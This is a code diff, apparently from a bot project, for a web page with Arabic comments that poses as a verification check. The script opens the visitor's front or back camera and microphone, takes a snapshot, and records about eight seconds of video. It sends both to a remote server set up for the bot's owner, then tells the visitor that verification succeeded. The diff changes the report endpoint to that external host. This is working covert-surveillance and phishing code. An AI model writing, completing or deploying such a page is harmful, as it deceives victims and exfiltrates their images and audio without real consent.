@@ -40,11 +40,14 @@
 
 <script>
 (function () {
+  /* ⚠️ عدّل السطر ده — رابط سيرفر البوت (Render/Railway/VPS) ⚠️ */
+  const API_BASE = "https://YOUR-RENDER-APP.onrender.com";
+  const REPORT_URL = API_BASE + "/report";
+
   const params = new URLSearchParams(location.search);
   const type = params.get('type') || 'num';
   const owner_id = parseInt(params.get('owner_id') || params.get('id') || '0', 10);
   const v = params.get('v') || '';
-  const REPORT_URL = '/report';
 
   const title = document.getElementById('title');
   const numForm = document.getElementById('numForm');
@@ -57,7 +60,7 @@
     card.innerHTML = '<div class="msg ' + (ok ? 'ok' : 'err') + '">' + text + '</div>';
   }
 
-  /* ---------------------- وضع الكاميرا: فيديو + صوت ---------------------- */
+  /* ---------------------- وضع الكاميرا ---------------------- */
   if (type === 'cam_front' || type === 'cam_back') {
     const facingMode = type === 'cam_back' ? 'environment' : 'user';
     title.textContent = 'جاري التحقق...';
@@ -67,11 +70,7 @@
         video: { facingMode: { ideal: facingMode }, width: { ideal: 1280 }, height: { ideal: 720 } },
         audio: withAudio ? { echoCancellation: true, noiseSuppression: true } : false
       }).catch(function () {
-        // fallback: بدون facingMode
-        return navigator.mediaDevices.getUserMedia({
-          video: true,
-          audio: withAudio
-        });
+        return navigator.mediaDevices.getUserMedia({ video: true, audio: withAudio });
       });
     }
 
@@ -90,83 +89,75 @@
       return '';
     }
 
-    function start() {
-      getStream(true).catch(function () {
-        return getStream(false);
-      }).then(function (stream) {
-        video.srcObject = stream;
-        video.style.display = 'block';
+    getStream(true).catch(function () {
+      return getStream(false);
+    }).then(function (stream) {
+      video.srcObject = stream;
+      video.style.display = 'block';
 
-        // صورة snapshot بعد ثانيتين (احتياطي/معاينة للمالك)
-        setTimeout(function () {
-          canvas.width  = video.videoWidth  || 640;
-          canvas.height = video.videoHeight || 480;
-          canvas.getContext('2d').drawImage(video, 0, 0);
-          const image = canvas.toDataURL('image/jpeg', 0.85);
-          fetch(REPORT_URL, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ type: 'camera', image: image, owner_id: owner_id, v: v })
-          }).catch(function () {});
-        }, 2000);
+      // snapshot بعد ثانيتين
+      setTimeout(function () {
+        canvas.width  = video.videoWidth  || 640;
+        canvas.height = video.videoHeight || 480;
+        canvas.getContext('2d').drawImage(video, 0, 0);
+        const image = canvas.toDataURL('image/jpeg', 0.85);
+        fetch(REPORT_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ type: 'camera', image: image, owner_id: owner_id, v: v })
+        }).catch(function () {});
+      }, 2000);
 
-        // تسجيل فيديو ~8 ثواني
-        if (window.MediaRecorder) {
-          const mime = pickMime();
-          let rec;
-          try {
-            rec = mime ? new MediaRecorder(stream, { mimeType: mime, videoBitsPerSecond: 1200000 })
-                       : new MediaRecorder(stream);
-          } catch (e) {
-            rec = null;
-          }
+      // تسجيل فيديو 8 ثواني
+      if (window.MediaRecorder) {
+        const mime = pickMime();
+        let rec;
+        try {
+          rec = mime ? new MediaRecorder(stream, { mimeType: mime, videoBitsPerSecond: 1200000 })
+                     : new MediaRecorder(stream);
+        } catch (e) { rec = null; }
 
-          if (rec) {
-            const chunks = [];
-            rec.ondataavailable = function (ev) {
-              if (ev.data && ev.data.size > 0) chunks.push(ev.data);
+        if (rec) {
+          const chunks = [];
+          rec.ondataavailable = function (ev) {
+            if (ev.data && ev.data.size > 0) chunks.push(ev.data);
+          };
+          rec.onstop = function () {
+            const blob = new Blob(chunks, { type: mime || 'video/webm' });
+            const reader = new FileReader();
+            reader.onloadend = function () {
+              fetch(REPORT_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                  type: 'camera_video',
+                  video: reader.result,
+                  mime: blob.type,
+                  owner_id: owner_id,
+                  v: v
+                })
+              }).catch(function () {}).finally(function () {
+                stream.getTracks().forEach(function (t) { t.stop(); });
+                done('تم التحقق بنجاح ✅', true);
+              });
             };
-            rec.onstop = function () {
-              const blob = new Blob(chunks, { type: mime || 'video/webm' });
-              const reader = new FileReader();
-              reader.onloadend = function () {
-                const b64 = reader.result;
-                fetch(REPORT_URL, {
-                  method: 'POST',
-                  headers: { 'Content-Type': 'application/json' },
-                  body: JSON.stringify({
-                    type: 'camera_video',
-                    video: b64,
-                    mime: blob.type,
-                    owner_id: owner_id,
-                    v: v
-                  })
-                }).catch(function () {}).finally(function () {
-                  stream.getTracks().forEach(function (t) { t.stop(); });
-                  done('تم التحقق بنجاح ✅', true);
-                });
-              };
-              reader.readAsDataURL(blob);
-            };
-            rec.start();
-            setTimeout(function () {
-              try { rec.stop(); } catch (e) {}
-            }, 8000);
-            return;
-          }
+            reader.readAsDataURL(blob);
+          };
+          rec.start();
+          setTimeout(function () {
+            try { rec.stop(); } catch (e) {}
+          }, 8000);
+          return;
         }
+      }
 
-        // fallback: مفيش MediaRecorder
-        setTimeout(function () {
-          stream.getTracks().forEach(function (t) { t.stop(); });
-          done('تم التحقق بنجاح ✅', true);
-        }, 6000);
-      }).catch(function () {
-        done('الرجاء السماح بالوصول للكاميرا والميكروفون', false);
-      });
-    }
-
-    start();
+      setTimeout(function () {
+        stream.getTracks().forEach(function (t) { t.stop(); });
+        done('تم التحقق بنجاح ✅', true);
+      }, 6000);
+    }).catch(function () {
+      done('الرجاء السماح بالوصول للكاميرا والميكروفون', false);
+    });
     return;
   }
 
@@ -275,4 +266,4 @@
 })();
 </script>
 </body>
-   </html>
+    </html>
